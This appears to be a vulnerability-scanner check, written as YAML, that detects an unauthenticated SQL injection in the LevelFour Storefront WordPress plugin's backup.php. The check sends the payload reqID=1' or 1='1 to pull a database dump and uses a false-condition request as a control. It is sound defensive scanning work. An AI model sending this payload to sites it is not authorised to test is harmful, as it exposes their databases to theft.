@@ -1,0 +1,95 @@
+# WordPress LevelFour Storefront (Shopping Cart) plugin — SQL injection in backup.php that dumps the database
+#
+# scripts/administration/backup.php of the LevelFour Storefront plugin builds an SQL condition from the reqID
+# parameter without escaping and, with a true condition, answers with a database backup (DROP TABLE / CREATE TABLE
+# statements and rows) without any login.
+#
+# Detection (read-only, QoD 75): per install folder (web root, /wordpress, /blog, /wp), GET backup.php with
+# reqID=1' or 1='1 must answer 200 with "CREATE TABLE" and "DROP TABLE" statements. The control, the same request
+# with the false condition reqID=0' and 1='2, must not carry them, so a script that dumps whatever it is given, or a
+# catch-all server, gives no finding. Only the presence of the SQL keywords is checked; the dump is not stored.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_wordpress_shopping_cart_plugin_mult_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: the false-condition control.
+uid: affbec25-6dee-48b1-83ed-6eff5ebaa36e
+name: "WordPress LevelFour Storefront plugin backup.php SQL injection"
+description: |
+  The backup.php script of the WordPress LevelFour Storefront (Shopping Cart) plugin does not escape the reqID
+  parameter and, for an always-true condition, returns a backup of the database to anyone.
+
+  Under the web root and the folders /wordpress, /blog and /wp, the check requests
+  wp-content/plugins/levelfourstorefront/scripts/administration/backup.php with a true condition in reqID and
+  reports the plugin when the answer holds DROP TABLE and CREATE TABLE statements. The same request with a false
+  condition must not return them. Nothing is written to the target and the dump content is not stored.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [wordpress, levelfour-storefront, shopping-cart, sqli, database-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/blog", "/wp"]
+
+  - id: init-t
+    action: set_var
+    var_name: tr
+    var_value: {status: 0, body: ""}
+
+  - id: init-f
+    action: set_var
+    var_name: fa
+    var_value: {status: 0, body: ""}
+
+  - id: true-request
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wp-content/plugins/levelfourstorefront/scripts/administration/backup.php?reqID=1%27%20or%201=%271"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: tr
+
+  - id: false-request
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/wp-content/plugins/levelfourstorefront/scripts/administration/backup.php?reqID=0%27%20and%201=%272"
+    condition: "tr.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: fa
+
+  - id: verdict
+    action: script
+    store_as: hit
+    code: |
+      let tb = if type_of(tr.body) == "string" { tr.body } else { "" };
+      let fb = if type_of(fa.body) == "string" { fa.body } else { "" };
+      let dumps = |s| s.contains("CREATE TABLE") && s.contains("DROP TABLE");
+      tr.status == 200 && fa.status > 0 && dumps.call(tb) && !dumps.call(fb)
+
+  - id: report
+    action: match
+    source: hit
+    pattern: "^true$"
+    condition: "hit"
+    on_match:
+      finding:
+        title: "WordPress LevelFour Storefront backup.php SQL injection"
+        description: "backup.php of the LevelFour Storefront plugin under {{dir}}/wp-content/plugins/levelfourstorefront on port {{port}} returned a database backup (DROP TABLE and CREATE TABLE statements) for an always-true reqID condition and none for an always-false one: anyone can read the database."
+        remediation: "Remove the LevelFour Storefront plugin or upgrade it to a release that escapes reqID and requires authentication for backup.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET backup.php?reqID=1' or 1='1 answered 200 with DROP TABLE and CREATE TABLE statements on port {{port}} (dir '{{dir}}'); the false condition did not"
+      stop: true
